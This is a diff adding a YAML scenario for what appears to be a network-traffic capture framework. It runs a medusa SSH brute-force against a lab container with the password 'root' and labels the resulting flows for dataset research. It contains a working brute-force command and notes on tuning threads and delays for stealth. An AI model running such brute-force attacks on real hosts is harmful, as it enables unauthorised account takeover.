@@ -1,0 +1,60 @@
+type: single-target
+# SSH brute-force with medusa. There is no well-maintained official medusa image (and medusa is NOT
+# in Alpine's main/community repos), so we start from `ubuntu` and `apt-get install medusa` at
+# runtime -- Ubuntu's universe repo ships medusa with the ssh module built in, so no compilation is
+# needed (contrast hydra-ssh.yaml which uses a prebuilt hydra image, and patator-ssh.yaml which
+# installs py3-paramiko on Alpine). The tiny inline wordlist ends with the target's real password
+# ("root"). `-f` makes medusa stop scanning the host after the first valid credential and exit 0 ->
+# ConCap marks the scenario successful and runs flow extraction (no `partial-` artifacts). `-t 4`
+# caps parallel logins so the flows stay clean/reproducible.
+attacker:
+  name: medusa
+  image: ubuntu:22.04
+  # Wordlist knobs (in the awk below): N = number of password guesses generated; K = which line
+  # holds the real password ("root"), so the tool cracks at attempt K. Set K > N to never crack.
+  atkCommand: >-
+    apt-get update && DEBIAN_FRONTEND=noninteractive apt-get install -y --no-install-recommends medusa &&
+    awk -v n=50 -v k=20 'BEGIN{for(i=1;i<=n;i++){if(i==k)print "root";else printf "pw%06d\n",i}}' > /tmp/wl.txt &&
+    medusa -h $TARGET_IP -n 22 -u root -P /tmp/wl.txt -M ssh -f -t 4 -r 0
+  # atkTime omitted on purpose: the command self-terminates (`-f` on success, or the short wordlist
+  # is exhausted) and exits 0. With a LARGE wordlist add e.g. `atkTime: 300s` -- but ConCap prepends
+  # `timeout <atkTime>` which only binds the FIRST command in the `&&` chain; to hard-cap the brute
+  # force itself, wrap the whole command in `sh -c "..."`.
+  #
+  # ---- TUNING KNOBS (documented; not applied here) ----
+  #   Concurrency / threads: `-t N` = logins tested concurrently per host (we use 4). `-T N` = hosts
+  #     tested concurrently (only relevant with multiple targets).
+  #   Fully sequential (one attempt at a time): `-t 1`.
+  #   Inter-attempt delay / timing (stealth): `-r SECONDS` = sleep between retry attempts (default 3),
+  #     `-R N` = retries on error (default 3). Medusa has no per-guess delay flag, so throttle via
+  #     `-t 1` plus `-r`.
+  #   Connection reuse / persistence: like hydra, medusa opens a FRESH connection per guess -- no
+  #     reuse knob; lower `-t` to shrink the flow count.
+  cpuRequest: 300m
+  memRequest: 512Mi
+target:
+  name: sshd
+  image: rastasheep/ubuntu-sshd:18.04   # OpenSSH on port 22; root password is "root"
+  cpuRequest: 200m
+  memRequest: 256Mi
+  startupProbe:
+    tcpSocket:
+      port: 22
+    initialDelaySeconds: 3
+    periodSeconds: 3
+    failureThreshold: 20
+network:
+  bandwidth: 100mbit
+  queueSize: 100ms
+  limit: 10000
+  delay: 0ms
+  jitter: 0ms
+  distribution: normal
+  loss: 0%
+  corrupt: 0%
+  duplicate: 0%
+  seed: "0"
+labels:
+  label: 1
+  category: "brute-force"
+  subcategory: "ssh-medusa"
